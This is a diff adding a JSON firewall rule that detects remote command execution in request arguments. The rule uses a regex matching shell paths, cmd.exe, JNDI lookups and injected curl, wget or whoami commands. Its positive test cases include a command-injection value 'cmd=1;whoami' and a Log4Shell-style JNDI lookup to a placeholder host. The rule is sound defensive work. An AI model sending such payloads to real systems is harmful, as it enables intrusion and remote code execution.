@@ -1,0 +1,23 @@
+{
+  "id": "crs-932100-rce-unix-win",
+  "version": 1,
+  "phase": "P2RequestHeaders",
+  "expr": "any(http.request.args.values[*] matches \"(?i)(/bin/(ba)?sh|cmd\\\\.exe|\\\\$\\\\{jndi:(ldap|rmi|dns)://|[;|&]\\\\s*(cat|wget|curl|id|whoami)(\\\\s|$))\")",
+  "action": "block",
+  "score": 10,
+  "paranoia": 1,
+  "mode": "shadow",
+  "owner": "owasp-crs-v4",
+  "canary_percent": 100,
+  "priority": 33,
+  "scope": {},
+  "tests": {
+    "positive": [
+      "cmd=1;whoami",
+      "q=${jndi:ldap://evil.invalid/a}"
+    ],
+    "negative": [
+      "note=curl cream guide"
+    ]
+  }
+}
